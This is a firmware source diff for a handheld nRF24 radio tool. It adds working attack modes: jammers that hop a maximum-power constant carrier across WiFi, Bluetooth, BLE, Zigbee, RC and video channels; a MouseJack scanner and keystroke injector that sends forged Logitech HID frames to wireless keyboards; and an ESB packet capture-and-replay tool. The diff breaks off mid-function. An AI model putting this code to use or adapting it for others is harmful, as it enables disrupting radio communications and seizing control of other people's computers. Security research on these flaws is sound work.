@@ -34,16 +34,42 @@
 
 #include "div_rt.h"
 #include "div_svc.h"
+#include "div_nrf_facts.h"
 #include "shared.h"
 #include "utils.h"
+
+// Bridges into the vendored upstream bluetooth.cpp MouseJack helpers.
+namespace MouseJack {
+bool analyzeForService(
+    const uint8_t* p,
+    int len,
+    char* vendorOut,
+    size_t vendorSz,
+    bool* vulnOut,
+    uint8_t addrOut[5]);
+}  // namespace MouseJack
+namespace MouseJackInject {
+bool charToHidForService(char c, uint8_t* modifier, uint8_t* key);
+uint8_t logitechChecksumForService(const uint8_t* p, int len);
+}  // namespace MouseJackInject
 
 namespace divsvc {
 namespace {
 
 constexpr const char* kScanTool = "nrf.scanner";
 constexpr const char* kEsbTool = "nrf.esb_sniff";
+constexpr const char* kProtoKillTool = "nrf.proto_kill";
+constexpr const char* kBleJammerTool = "ble.jammer";
+constexpr const char* kMjScanTool = "nrf.mousejack_scan";
+constexpr const char* kMjInjectTool = "nrf.mousejack_inject";
+constexpr const char* kEsbReplayTool = "nrf.esb_replay";
 constexpr const char* kScanOwner = "nrf.scanner";
 constexpr const char* kEsbOwner = "nrf.esb_sniff";
+constexpr const char* kProtoKillOwner = "nrf.proto_kill";
+constexpr const char* kBleJammerOwner = "ble.jammer";
+constexpr const char* kMjScanOwner = "nrf.mousejack_scan";
+constexpr const char* kMjInjectOwner = "nrf.mousejack_inject";
+constexpr const char* kEsbReplayOwner = "nrf.esb_replay";
 
 // Radio under test: #1 (shared.h CE_PIN_1 15 / CSN_PIN_1 4) is the default, with
 // #2 (47/48, no IR conflict) as a fallback. R1 evidence: #1 did not answer at
@@ -82,7 +108,16 @@ const uint8_t kPromiscAddr[5] = {0xAA, 0xAA, 0xAA, 0xAA, 0xAA};
 const uint8_t kAddrPipe1[5] = {'1', 'N', 'o', 'd', 'e'};
 const uint8_t kAddrPipe2[5] = {'2', 'N', 'o', 'd', 'e'};
 
-enum Mode : uint8_t { M_IDLE = 0, M_SPECTRUM, M_ESB };
+enum Mode : uint8_t {
+  M_IDLE = 0,
+  M_SPECTRUM,
+  M_ESB,
+  M_JAM,
+  M_MJSCAN,
+  M_MJINJECT,
+  M_RP_CAPTURE,
+  M_RP_REPLAY,
+};
 
 Mode s_mode = M_IDLE;
 const char* s_owner = nullptr;
@@ -104,6 +139,73 @@ uint8_t s_lastLen = 0;
 uint8_t s_lastPipe = 0;
 uint32_t s_lastRxMs = 0;
 uint32_t s_esbRxSent = 0;
+
+// ── jamming (ble.jammer / nrf.proto_kill) ──────────────────────────────────
+constexpr uint32_t kJamSessionMs = 30000;
+constexpr uint32_t kJamHopMs = 10;
+constexpr uint32_t kJamEventMs = 500;
+const char* s_jamTool = nullptr;
+char s_jamModeName[16] = "";
+const uint8_t* s_jamChannels = nullptr;
+int s_jamChannelCount = 0;
+int s_jamChannelIdx = 0;
+uint8_t s_jamChannel = 0;
+uint32_t s_jamStartMs = 0;
+uint32_t s_jamLastHopMs = 0;
+uint32_t s_jamLastEventMs = 0;
+
+// ── MouseJack scan/inject (shared target list) ─────────────────────────────
+constexpr uint8_t kMjMaxTargets = 12;
+constexpr uint32_t kMjHopMs = 60;
+constexpr uint32_t kMjEventMs = 200;
+constexpr uint32_t kMjInjectKeyMs = 12;
+struct MjTarget {
+  uint8_t addr[5];
+  uint8_t channel;
+  bool used;
+  bool vuln;
+  uint16_t hits;
+  char vendor[12];
+};
+MjTarget s_mjTargets[kMjMaxTargets];
+uint8_t s_mjCount = 0;
+uint8_t s_mjVuln = 0;
+uint32_t s_mjPackets = 0;
+int s_mjHopIdx = 0;
+uint8_t s_mjChannel = 0;
+uint32_t s_mjLastHopMs = 0;
+uint32_t s_mjLastEventMs = 0;
+char s_mjEventLine[96] = "";
+
+int s_injTarget = 0;
+int s_injPayload = 0;
+const char* s_injText = nullptr;
+size_t s_injTextLen = 0;
+size_t s_injCharIdx = 0;
+int s_injTryIdx = 0;
+bool s_injKeyDown = false;
+bool s_injSentKeepalive = false;
+uint32_t s_injLastStepMs = 0;
+uint32_t s_injSent = 0;
+
+// ── ESB replay capture/replay ──────────────────────────────────────────────
+constexpr uint8_t kRpMaxCaptures = 8;
+constexpr uint32_t kRpHopMs = 80;
+struct RpCapture {
+  uint8_t channel;
+  uint8_t len;
+  uint8_t data[kEsbPayload];
+};
+RpCapture s_rpCaps[kRpMaxCaptures];
+uint8_t s_rpCount = 0;
+int s_rpHopIdx = 0;
+uint8_t s_rpChannel = 0;
+uint32_t s_rpLastHopMs = 0;
+uint32_t s_rpHeard = 0;
+int s_rpReplayIdx = 0;
+int s_rpBurstsLeft = 0;
+uint32_t s_rpReplayLastMs = 0;
+int s_rpReplayStep = 0;
 
 const char* modeName() {
   switch (s_mode) {
@@ -361,8 +463,383 @@ void esbDrain(uint32_t now) {
   }
 }
 
+const divcore::ParamVal* findParam(const divcore::CmdIn& c, const char* k) {
+  for (int i = 0; i < c.nparams; ++i)
+    if (strcmp(c.params[i].k, k) == 0) return &c.params[i];
+  return nullptr;
+}
+
+bool protoKillChannelsFor(const char* mode, const uint8_t** out, int* n) {
+  if (strcmp(mode, "wifi") == 0) {
+    *out = divnrf::kWifiChannels;
+    *n = sizeof divnrf::kWifiChannels;
+  } else if (strcmp(mode, "bluetooth") == 0) {
+    *out = divnrf::kBluetoothChannels;
+    *n = sizeof divnrf::kBluetoothChannels;
+  } else if (strcmp(mode, "ble") == 0) {
+    *out = divnrf::kBleChannels;
+    *n = sizeof divnrf::kBleChannels;
+  } else if (strcmp(mode, "usb") == 0) {
+    *out = divnrf::kUsbChannels;
+    *n = sizeof divnrf::kUsbChannels;
+  } else if (strcmp(mode, "video") == 0) {
+    *out = divnrf::kVideoChannels;
+    *n = sizeof divnrf::kVideoChannels;
+  } else if (strcmp(mode, "rc") == 0) {
+    *out = divnrf::kRcChannels;
+    *n = sizeof divnrf::kRcChannels;
+  } else if (strcmp(mode, "zigbee") == 0) {
+    *out = divnrf::kZigbeeChannels;
+    *n = sizeof divnrf::kZigbeeChannels;
+  } else if (strcmp(mode, "nrf24") == 0) {
+    *out = divnrf::kNrf24Channels;
+    *n = sizeof divnrf::kNrf24Channels;
+  } else {
+    return false;
+  }
+  return true;
+}
+
+bool bleJammerChannelsFor(const char* mode, const uint8_t** out, int* n) {
+  if (strcmp(mode, "ble") == 0) {
+    *out = divnrf::kBleChannels;
+    *n = sizeof divnrf::kBleChannels;
+  } else if (strcmp(mode, "bluetooth") == 0) {
+    *out = divnrf::kBluetoothChannels;
+    *n = sizeof divnrf::kBluetoothChannels;
+  } else {
+    return false;
+  }
+  return true;
+}
+
+void finishJam(uint16_t code, const char* why) {
+  const uint32_t ms = millis() - s_jamStartMs;
+  const char* tool = s_jamTool ? s_jamTool : kProtoKillTool;
+  const uint8_t ch = s_jamChannel;
+  radioEnd();
+  releaseRun();
+  s_mode = M_IDLE;
+  s_stopReq = false;
+  s_irHeld = false;
+  char line[120];
+  char data[96];
+  if (code == divcore::OK)
+    snprintf(line, sizeof line, "OK jammer stopped (%s)", why ? why : "-");
+  else
+    snprintf(line, sizeof line, "ERR jammer %s", why ? why : "failed");
+  snprintf(data, sizeof data, "{\"state\":\"idle\",\"ch\":%u,\"channels\":%d}",
+           static_cast<unsigned>(ch), s_jamChannelCount);
+  divrt::emitDone(tool, "start", s_cseq, code == divcore::OK, code, line, data, ms);
+  divrt::setTool(tool, "idle");
+}
+
+uint16_t startJam(const divcore::CmdIn& cmd, const char* tool, const char* modeName,
+                  const uint8_t* chans, int n, bool holdIr, const char** busyGroup) {
+  const uint8_t groups = divrt::GRP_SPI | (holdIr ? divrt::GRP_IR : 0);
+  const uint16_t rc = acquireRun(groups, tool, busyGroup);
+  if (rc != divcore::OK) return rc;
+  s_cseq = cmd.cseq;
+  s_startMs = millis();
+  s_stopReq = false;
+  s_irHeld = holdIr;
+  s_mode = M_JAM;
+  s_jamTool = tool;
+  snprintf(s_jamModeName, sizeof s_jamModeName, "%s", modeName);
+  s_jamChannels = chans;
+  s_jamChannelCount = n;
+  s_jamChannelIdx = 0;
+  s_jamChannel = chans[0];
+  s_jamStartMs = millis();
+  s_jamLastHopMs = millis();
+  s_jamLastEventMs = millis();
+  if (!radioBegin(false)) {
+    finishJam(divcore::HW_FAULT, "no nrf24");
+    return divcore::HW_FAULT;
+  }
+  s_rf->setAutoAck(false);
+  s_rf->stopListening();
+  s_rf->setRetries(0, 0);
+  s_rf->setPALevel(RF24_PA_MAX, true);
+  s_rf->setDataRate(RF24_2MBPS);
+  s_rf->setCRCLength(RF24_CRC_DISABLED);
+  s_rf->startConstCarrier(RF24_PA_MAX, s_jamChannel);
+  divrt::setTool(tool, "running", 0, 0, 0);
+  Serial.printf("[svc] %s start mode=%s channels=%d radio=%s\n", tool, modeName, n,
+                s_rfLabel);
+  return divcore::OK;
+}
+
+void mjRecomputeVuln() {
+  uint8_t v = 0;
+  for (uint8_t i = 0; i < s_mjCount; ++i)
+    if (s_mjTargets[i].vuln) ++v;
+  s_mjVuln = v;
+}
+
+void mjUpsert(const uint8_t addr[5], uint8_t ch, const char* vendor, bool vuln) {
+  for (uint8_t i = 0; i < s_mjCount; ++i) {
+    if (memcmp(s_mjTargets[i].addr, addr, 5) == 0) {
+      MjTarget& t = s_mjTargets[i];
+      t.channel = ch;
+      t.hits = static_cast<uint16_t>(t.hits + 1);
+      if (vuln && !t.vuln) t.vuln = true;
+      if (vendor && vendor[0]) snprintf(t.vendor, sizeof t.vendor, "%s", vendor);
+      mjRecomputeVuln();
+      return;
+    }
+  }
+  if (s_mjCount >= kMjMaxTargets) return;
+  MjTarget& t = s_mjTargets[s_mjCount++];
+  memset(&t, 0, sizeof t);
+  memcpy(t.addr, addr, 5);
+  t.channel = ch;
+  t.used = true;
+  t.vuln = vuln;
+  t.hits = 1;
+  if (vendor) snprintf(t.vendor, sizeof t.vendor, "%s", vendor);
+  mjRecomputeVuln();
+}
+
+void finishMjScan(uint16_t code, const char* why) {
+  const uint32_t ms = millis() - s_startMs;
+  radioEnd();
+  releaseRun();
+  s_mode = M_IDLE;
+  s_stopReq = false;
+  s_irHeld = false;
+  char line[140];
+  char data[96];
+  if (code == divcore::OK)
+    snprintf(line, sizeof line, "OK scan packets=%lu devices=%u vuln=%u",
+             static_cast<unsigned long>(s_mjPackets), static_cast<unsigned>(s_mjCount),
+             static_cast<unsigned>(s_mjVuln));
+  else
+    snprintf(line, sizeof line, "ERR scan %s packets=%lu", why ? why : "failed",
+             static_cast<unsigned long>(s_mjPackets));
+  snprintf(data, sizeof data, "{\"packets\":%lu,\"devices\":%u,\"vuln\":%u}",
+           static_cast<unsigned long>(s_mjPackets), static_cast<unsigned>(s_mjCount),
+           static_cast<unsigned>(s_mjVuln));
+  divrt::emitDone(kMjScanTool, "scan", s_cseq, code == divcore::OK, code, line, data, ms);
+  divrt::setTool(kMjScanTool, "idle");
+}
+
+uint16_t startMjScan(const divcore::CmdIn& cmd, const char** busyGroup) {
+  const uint16_t rc = acquireRun(divrt::GRP_SPI, kMjScanOwner, busyGroup);
+  if (rc != divcore::OK) return rc;
+  s_cseq = cmd.cseq;
+  s_startMs = millis();
+  s_stopReq = false;
+  s_irHeld = false;
+  s_mode = M_MJSCAN;
+  memset(s_mjTargets, 0, sizeof s_mjTargets);
+  s_mjCount = 0;
+  s_mjVuln = 0;
+  s_mjPackets = 0;
+  s_mjHopIdx = 0;
+  s_mjChannel = divnrf::kMjChannels[0];
+  s_mjLastHopMs = millis();
+  s_mjLastEventMs = millis();
+  if (!radioBegin(false)) {
+    finishMjScan(divcore::HW_FAULT, "no nrf24");
+    return divcore::HW_FAULT;
+  }
+  s_rf->setAddressWidth(5);
+  s_rf->setAutoAck(false);
+  s_rf->stopListening();
+  s_rf->setRetries(0, 0);
+  s_rf->setDataRate(RF24_2MBPS);
+  s_rf->setCRCLength(RF24_CRC_DISABLED);
+  s_rf->setPayloadSize(kEsbPayload);
+  s_rf->openReadingPipe(0, divnrf::kMjPromiscAddr);
+  s_rf->setChannel(s_mjChannel);
+  s_rf->startListening();
+  divrt::setTool(kMjScanTool, "scanning", 0, 0, 0);
+  Serial.printf("[svc] nrf.mousejack_scan start radio=%s\n", s_rfLabel);
+  return divcore::OK;
+}
+
+void finishMjInject(uint16_t code, const char* why) {
+  const uint32_t ms = millis() - s_startMs;
+  radioEnd();
+  releaseRun();
+  s_mode = M_IDLE;
+  s_stopReq = false;
+  s_irHeld = false;
+  char line[120];
+  char data[96];
+  if (code == divcore::OK)
+    snprintf(line, sizeof line, "OK inject sent=%lu (%s)",
+             static_cast<unsigned long>(s_injSent), why ? why : "done");
+  else
+    snprintf(line, sizeof line, "ERR inject %s sent=%lu", why ? why : "failed",
+             static_cast<unsigned long>(s_injSent));
+  snprintf(data, sizeof data, "{\"sent\":%lu,\"target\":%d}",
+           static_cast<unsigned long>(s_injSent), s_injTarget);
+  divrt::emitDone(kMjInjectTool, "inject", s_cseq, code == divcore::OK, code, line, data,
+                  ms);
+  divrt::setTool(kMjInjectTool, "idle");
+}
+
+void injWriteHid(uint8_t modifier, uint8_t key) {
+  uint8_t frame[10] = {0x00, 0xC1, modifier, key, 0, 0, 0, 0, 0, 0};
+  frame[9] = MouseJackInject::logitechChecksumForService(frame, 10);
+  s_rf->write(frame, 10);
+}
+
+void injWriteKeepalive() {
+  uint8_t payload[5] = {0x00, 0x40, 0x4F, 110, 0};
+  payload[4] = MouseJackInject::logitechChecksumForService(payload, 5);
+  s_rf->write(payload, 5);
+}
+
+uint16_t startMjInject(const divcore::CmdIn& cmd, int target, int payloadIdx,
+                       const char** busyGroup) {
+  const uint16_t rc = acquireRun(divrt::GRP_SPI, kMjInjectOwner, busyGroup);
+  if (rc != divcore::OK) return rc;
+  s_cseq = cmd.cseq;
+  s_startMs = millis();
+  s_stopReq = false;
+  s_irHeld = false;
+  s_mode = M_MJINJECT;
+  s_injTarget = target;
+  s_injPayload = payloadIdx;
+  s_injText = divnrf::kInjPayloads[payloadIdx];
+  s_injTextLen = strlen(s_injText);
+  s_injCharIdx = 0;
+  s_injTryIdx = 0;
+  s_injKeyDown = false;
+  s_injSentKeepalive = false;
+  s_injSent = 0;
+  s_injLastStepMs = millis();
+  if (!radioBegin(false)) {
+    finishMjInject(divcore::HW_FAULT, "no nrf24");
+    return divcore::HW_FAULT;
+  }
+  s_rf->setAddressWidth(5);
+  s_rf->setAutoAck(false);
+  s_rf->stopListening();
+  s_rf->setRetries(0, 0);
+  s_rf->setDataRate(RF24_2MBPS);
+  s_rf->setCRCLength(RF24_CRC_16);
+  s_rf->openWritingPipe(s_mjTargets[target].addr);
+  s_rf->setChannel(s_mjTargets[target].channel);
+  divrt::setTool(kMjInjectTool, "running", 0, 0, 0);
+  Serial.printf("[svc] nrf.mousejack_inject start target=%d payload=%d radio=%s\n", target,
+                payloadIdx, s_rfLabel);
+  return divcore::OK;
+}
+
+void finishRpCapture(uint16_t code, const char* why) {
+  const uint32_t ms = millis() - s_startMs;
+  radioEnd();
+  releaseRun();
+  s_mode = M_IDLE;
+  s_stopReq = false;
+  s_irHeld = false;
+  char line[120];
+  char data[96];
+  if (code == divcore::OK)
+    snprintf(line, sizeof line, "OK capture heard=%lu saved=%u",
+             static_cast<unsigned long>(s_rpHeard), static_cast<unsigned>(s_rpCount));
+  else
+    snprintf(line, sizeof line, "ERR capture %s heard=%lu", why ? why : "failed",
+             static_cast<unsigned long>(s_rpHeard));
+  snprintf(data, sizeof data, "{\"heard\":%lu,\"count\":%u}",
+           static_cast<unsigned long>(s_rpHeard), static_cast<unsigned>(s_rpCount));
+  divrt::emitDone(kEsbReplayTool, "capture", s_cseq, code == divcore::OK, code, line, data,
+                  ms);
+  divrt::setTool(kEsbReplayTool, "idle");
+}
+
+uint16_t startEsbCapture(const divcore::CmdIn& cmd, const char** busyGroup) {
+  const uint16_t rc = acquireRun(divrt::GRP_SPI, kEsbReplayOwner, busyGroup);
+  if (rc != divcore::OK) return rc;
+  s_cseq = cmd.cseq;
+  s_startMs = millis();
+  s_stopReq = false;
+  s_irHeld = false;
+  s_mode = M_RP_CAPTURE;
+  memset(s_rpCaps, 0, sizeof s_rpCaps);
+  s_rpCount = 0;
+  s_rpHeard = 0;
+  s_rpHopIdx = 0;
+  s_rpChannel = divnrf::kEsbReplayHopChannels[0];
+  s_rpLastHopMs = millis();
+  if (!radioBegin(false)) {
+    finishRpCapture(divcore::HW_FAULT, "no nrf24");
+    return divcore::HW_FAULT;
+  }
+  s_rf->setAddressWidth(5);
+  s_rf->setAutoAck(false);
+  s_rf->stopListening();
+  s_rf->setRetries(0, 0);
+  s_rf->setDataRate(RF24_2MBPS);
+  s_rf->setCRCLength(RF24_CRC_8);
+  s_rf->setPayloadSize(kEsbPayload);
+  s_rf->openReadingPipe(0, divnrf::kEsbPromiscAddr);
+  s_rf->setChannel(s_rpChannel);
+  s_rf->startListening();
+  divrt::setTool(kEsbReplayTool, "capturing", 0, 0, 0);
+  Serial.printf("[svc] nrf.esb_replay capture start radio=%s\n", s_rfLabel);
+  return divcore::OK;
+}
+
+void finishRpReplay(uint16_t code, const char* why) {
+  const uint32_t ms = millis() - s_startMs;
+  radioEnd();
+  releaseRun();
+  s_mode = M_IDLE;
+  s_stopReq = false;
+  s_irHeld = false;
+  char line[120];
+  char data[96];
+  if (code == divcore::OK)
+    snprintf(line, sizeof line, "OK replay index=%d (%s)", s_rpReplayIdx,
+             why ? why : "done");
+  else
+    snprintf(line, sizeof line, "ERR replay %s", why ? why : "failed");
+  snprintf(data, sizeof data, "{\"index\":%d,\"bursts\":4}", s_rpReplayIdx);
+  divrt::emitDone(kEsbReplayTool, "replay", s_cseq, code == divcore::OK, code, line, data,
+                  ms);
+  divrt::setTool(kEsbReplayTool, "idle");
+}
+
+uint16_t startEsbReplay(const divcore::CmdIn& cmd, int index, const char** busyGroup) {
+  const uint16_t rc = acquireRun(divrt::GRP_SPI, kEsbReplayOwner, busyGroup);
+  if (rc != divcore::OK) return rc;
+  s_cseq = cmd.cseq;
+  s_startMs = millis();
+  s_stopReq = false;
+  s_irHeld = false;
+  s_mode = M_RP_REPLAY;
+  s_rpReplayIdx = index;
+  s_rpBurstsLeft = 4;
+  s_rpReplayStep = 0;
+  s_rpReplayLastMs = 0;
+  if (!radioBegin(false)) {
+    finishRpReplay(divcore::HW_FAULT, "no nrf24");
+    return divcore::HW_FAULT;
+  }
+  s_rf->setAddressWidth(5);
+  s_rf->setAutoAck(false);
+  s_rf->stopListening();
+  s_rf->setRetries(0, 0);
+  s_rf->setDataRate(RF24_2MBPS);
+  s_rf->setCRCLength(RF24_CRC_16);
+  s_rf->setPayloadSize(kEsbPayload);
+  s_rf->openWritingPipe(divnrf::kEsbPromiscAddr);
+  s_rf->setChannel(s_rpCaps[index].channel);
+  divrt::setTool(kEsbReplayTool, "replaying", 0, 0, 0);
+  Serial.printf("[svc] nrf.esb_replay replay start index=%d ch=%u radio=%s\n", index,
+                static_cast<unsigned>(s_rpCaps[index].channel), s_rfLabel);
+  return divcore::OK;
+}
+
 // ── vtable ─────────────────────────────────────────────────────────────────
-bool owns_(const char* tool) { return tool && strncmp(tool, "nrf.", 4) == 0; }
+bool owns_(const char* tool) {
+  return tool && (strncmp(tool, "nrf.", 4) == 0 || strcmp(tool, "ble.jammer") == 0);
+}
 
 void begin_() {}
 
@@ -389,37 +866,324 @@ void tick_(uint32_t now) {
       return;
     }
     esbDrain(now);
+    return;
+  }
+  if (s_mode == M_JAM) {
+    if (feature_active || !s_radioReady) {
+      finishJam(divcore::HW_FAULT, "radio lost");
+      return;
+    }
+    if (s_stopReq) {
+      finishJam(divcore::OK, "client stop");
+      return;
+    }
+    if (now - s_jamStartMs >= kJamSessionMs) {
+      finishJam(divcore::OK, "30s limit");
+      return;
+    }
+    if (now - s_jamLastHopMs >= kJamHopMs) {
+      s_jamLastHopMs = now;
+      s_jamChannelIdx = (s_jamChannelIdx + 1) % s_jamChannelCount;
+      s_jamChannel = s_jamChannels[s_jamChannelIdx];
+      s_rf->setChannel(s_jamChannel);
+      s_rf->startConstCarrier(RF24_PA_MAX, s_jamChannel);
+    }
+    divrt::setTool(s_jamTool, "running", 0, 0, now - s_jamStartMs);
+    if (now - s_jamLastEventMs >= kJamEventMs) {
+      s_jamLastEventMs = now;
+      char line[120];
+      char data[96];
+      snprintf(line, sizeof line, "TX jammer mode=%s ch=%u", s_jamModeName,
+               static_cast<unsigned>(s_jamChannel));
+      snprintf(data, sizeof data, "{\"mode\":\"%s\",\"ch\":%u}",
+               s_jamModeName, static_cast<unsigned>(s_jamChannel));
+      divrt::emit("tx", s_jamTool, "start", s_cseq, 1, 0, line, data);
+    }
+    return;
+  }
+  if (s_mode == M_MJSCAN) {
+    if (feature_active || !s_radioReady) {
+      finishMjScan(divcore::HW_FAULT, "radio lost");
+      return;
+    }
+    if (s_stopReq) {
+      finishMjScan(divcore::OK, "client stop");
+      return;
+    }
+    if (now - s_mjLastHopMs >= kMjHopMs) {
+      s_mjLastHopMs = now;
+      s_mjHopIdx = (s_mjHopIdx + 1) % static_cast<int>(sizeof divnrf::kMjChannels);
+      s_mjChannel = divnrf::kMjChannels[s_mjHopIdx];
+      s_rf->setChannel(s_mjChannel);
+    }
+    uint8_t payload[kEsbPayload];
+    uint8_t guard = 0;
+    bool gotEvent = false;
+    while (s_rf->available() && guard < 6) {
+      s_rf->read(payload, kEsbPayload);
+      ++s_mjPackets;
+      ++guard;
+      char vendor[12] = "";
+      bool vuln = false;
+      uint8_t addr[5];
+      if (!MouseJack::analyzeForService(payload, kEsbPayload, vendor, sizeof vendor,
+                                        &vuln, addr)) {
+        continue;
+      }
+      mjUpsert(addr, s_mjChannel, vendor, vuln);
+      snprintf(s_mjEventLine, sizeof s_mjEventLine,
+               "RX mj %s %02X:%02X:%02X:%02X:%02X ch=%u%s", vendor, addr[0], addr[1],
+               addr[2], addr[3], addr[4], static_cast<unsigned>(s_mjChannel),
+               vuln ? " VULN" : "");
+      gotEvent = true;
+    }
+    if (gotEvent && now - s_mjLastEventMs >= kMjEventMs) {
+      s_mjLastEventMs = now;
+      char data[96];
+      snprintf(data, sizeof data, "{\"packets\":%lu,\"devices\":%u,\"vuln\":%u}",
+               static_cast<unsigned long>(s_mjPackets), static_cast<unsigned>(s_mjCount),
+               static_cast<unsigned>(s_mjVuln));
+      divrt::emit("rx", kMjScanTool, "scan", s_cseq, 1, divcore::OK, s_mjEventLine, data,
+                  0);
+    }
+    divrt::setTool(kMjScanTool, "scanning", 0, 0, now - s_startMs);
+    return;
+  }
+  if (s_mode == M_MJINJECT) {
+    if (feature_active || !s_radioReady) {
+      finishMjInject(divcore::HW_FAULT, "radio lost");
+      return;
+    }
+    if (s_stopReq) {
+      finishMjInject(divcore::OK, "client stop");
+      return;
+    }
+    if (!s_injSentKeepalive) {
+      if (now - s_injLastStepMs < 5) return;
+      injWriteKeepalive();
+      s_injSentKeepalive = true;
+      s_injLastStepMs = now;
+      return;
+    }
+    if (now - s_injLastStepMs < kMjInjectKeyMs) return;
+    if (s_injKeyDown) {
+      injWriteHid(0, 0);
+      s_injKeyDown = false;
+      s_injLastStepMs = now;
+      if (++s_injTryIdx >= 3) {
+        s_injTryIdx = 0;
+        ++s_injCharIdx;
+        ++s_injSent;
+      }
+      return;
+    }
+    uint8_t mod = 0;
+    uint8_t key = 0;
+    while (s_injCharIdx < s_injTextLen &&
+           !MouseJackInject::charToHidForService(s_injText[s_injCharIdx], &mod, &key)) {
+      ++s_injCharIdx;
+      s_injTryIdx = 0;
+    }
+    if (s_injCharIdx >= s_injTextLen) {
+      injWriteKeepalive();
+      finishMjInject(divcore::OK, "done");
+      return;
+    }
+    const MjTarget& t = s_mjTargets[s_injTarget];
+    const int chs[3] = {t.channel, (t.channel + 1) % 84, (t.channel + 83) % 84};
+    s_rf->setChannel(static_cast<uint8_t>(chs[s_injTryIdx]));
+    injWriteHid(mod, key);
+    s_injKeyDown = true;
+    s_injLastStepMs = now;
+    divrt::setTool(kMjInjectTool, "running", 0,
+                   static_cast<uint16_t>((s_injSent * 100u) /
+                                         (s_injTextLen ? s_injTextLen : 1)),
+                   now - s_startMs);
+    return;
+  }
+  if (s_mode == M_RP_CAPTURE) {
+    if (feature_active || !s_radioReady) {
+      finishRpCapture(divcore::HW_FAULT, "radio lost");
+      return;
+    }
+    if (s_stopReq) {
+      finishRpCapture(divcore::OK, "client stop");
+      return;
+    }
+    if (now - s_rpLastHopMs >= kRpHopMs) {
+      s_rpLastHopMs = now;
+      s_rpHopIdx =
+          (s_rpHopIdx + 1) % static_cast<int>(sizeof divnrf::kEsbReplayHopChannels);
+      s_rpChannel = divnrf::kEsbReplayHopChannels[s_rpHopIdx];
+      s_rf->setChannel(s_rpChannel);
+    }
+    uint8_t payload[kEsbPayload];
+    uint8_t guard = 0;
+    while (s_rf->available() && guard < 6) {
+      s_rf->read(payload, kEsbPayload);
+      ++s_rpHeard;
+      ++guard;
+      int len = kEsbPayload;
+      while (len > 1 && payload[len - 1] == 0x00) --len;
+      int zeros = 0;
+      int ff = 0;
+      for (int i = 0; i < len; ++i) {
+        if (payload[i] == 0x00) ++zeros;
+        if (payload[i] == 0xFF) ++ff;
+      }
+      if (len < 2 || zeros >= len - 1 || ff >= len - 1) continue;
+      if (s_rpCount > 0 && s_rpCaps[0].channel == s_rpChannel &&
+          s_rpCaps[0].len == len && memcmp(s_rpCaps[0].data, payload, len) == 0) {
+        continue;
+      }
+      for (int i = kRpMaxCaptures - 1; i > 0; --i) s_rpCaps[i] = s_rpCaps[i - 1];
+      s_rpCaps[0].channel = s_rpChannel;
+      s_rpCaps[0].len = static_cast<uint8_t>(len);
+      memset(s_rpCaps[0].data, 0, kEsbPayload);
+      memcpy(s_rpCaps[0].data, payload, len);
+      if (s_rpCount < kRpMaxCaptures) ++s_rpCount;
+    }
+    divrt::setTool(kEsbReplayTool, "capturing", 0, 0, now - s_startMs);
+    return;
+  }
+  if (s_mode == M_RP_REPLAY) {
+    if (feature_active || !s_radioReady) {
+      finishRpReplay(divcore::HW_FAULT, "radio lost");
+      return;
+    }
+    if (s_stopReq) {
+      finishRpReplay(divcore::OK, "client stop");
+      return;
+    }
+    if (s_rpBurstsLeft <= 0) {
+      finishRpReplay(divcore::OK, "done");
+      return;
+    }
+    if (now - s_rpReplayLastMs < 10) return;
+    const RpCapture& cap = s_rpCaps[s_rpReplayIdx];
+    uint8_t payload[kEsbPayload];
+    memcpy(payload, cap.data, kEsbPayload);
+    int ch = cap.channel;
+    if (s_rpReplayStep == 1) ch = (ch + 1) % 84;
+    s_rf->setChannel(static_cast<uint8_t>(ch));
+    s_rf->write(payload, kEsbPayload);
+    ++s_rpReplayStep;
+    --s_rpBurstsLeft;
+    s_rpReplayLastMs = now;
+    if (s_rpBurstsLeft <= 0) finishRpReplay(divcore::OK, "done");
+    return;
   }
 }
 
 uint16_t dispatch_(const divcore::CmdIn& cmd, char* why, size_t whyN,
                    const char** busyGroup) {
-  const bool isScanTool = strcmp(cmd.tool, kScanTool) == 0;
-  const bool isEsbTool = strcmp(cmd.tool, kEsbTool) == 0;
-  if (!isScanTool && !isEsbTool) {
-    // 37 tools are still LEGACY-served: they have no command surface yet.
-    if (why && whyN) snprintf(why, whyN, "legacy");
-    return divcore::UNSUPPORTED;
-  }
   if (strcmp(cmd.action, "stop") == 0) {
-    // Idempotent for both tools: always OK, finished in tick_().
+    // Idempotent for every nrf.* tool + ble.jammer: always OK, finished in tick_().
     if (s_mode != M_IDLE) s_stopReq = true;
     else {
       const char* o = divrt::owner();
-      if (o && o[0] && (strcmp(o, kScanOwner) == 0 || strcmp(o, kEsbOwner) == 0))
+      if (o && o[0] && (strncmp(o, "nrf.", 4) == 0 || strcmp(o, "ble.jammer") == 0))
         divrt::release(o);
-      const char* mine = isEsbTool ? kEsbTool : kScanTool;
       // Never stomp another tool's header: only clear the state we own.
-      if (strcmp(divcore::state().tool.id, mine) == 0) divrt::setTool(mine, "idle");
+      if (strcmp(divcore::state().tool.id, cmd.tool) == 0)
+        divrt::setTool(cmd.tool, "idle");
     }
     return divcore::OK;
   }
-  if (isScanTool) {
+  if (strcmp(cmd.tool, kScanTool) == 0) {
     if (strcmp(cmd.action, "start") == 0) return startSpectrum(cmd, busyGroup);
-  } else {
-    if (strcmp(cmd.action, "sniff") == 0) return startEsb(cmd, busyGroup);
+    if (why && whyN) snprintf(why, whyN, "action");
+    return divcore::UNSUPPORTED;
   }
-  if (why && whyN) snprintf(why, whyN, "action");
+  if (strcmp(cmd.tool, kEsbTool) == 0) {
+    if (strcmp(cmd.action, "sniff") == 0) return startEsb(cmd, busyGroup);
+    if (why && whyN) snprintf(why, whyN, "action");
+    return divcore::UNSUPPORTED;
+  }
+  if (strcmp(cmd.tool, kProtoKillTool) == 0 || strcmp(cmd.tool, kBleJammerTool) == 0) {
+    if (strcmp(cmd.action, "start") != 0) {
+      if (why && whyN) snprintf(why, whyN, "action");
+      return divcore::UNSUPPORTED;
+    }
+    const bool isBleJam = strcmp(cmd.tool, kBleJammerTool) == 0;
+    const char* mode = isBleJam ? "ble" : "wifi";
+    const divcore::ParamVal* mp = findParam(cmd, "mode");
+    if (mp) {
+      if (!mp->is_str) {
+        if (why && whyN) snprintf(why, whyN, "param:mode");
+        return divcore::BAD_PARAM;
+      }
+      mode = mp->s;
+    }
+    const uint8_t* chans = nullptr;
+    int n = 0;
+    const bool ok = isBleJam ? bleJammerChannelsFor(mode, &chans, &n)
+                             : protoKillChannelsFor(mode, &chans, &n);
+    if (!ok) {
+      if (why && whyN) snprintf(why, whyN, "param:mode");
+      return divcore::BAD_PARAM;
+    }
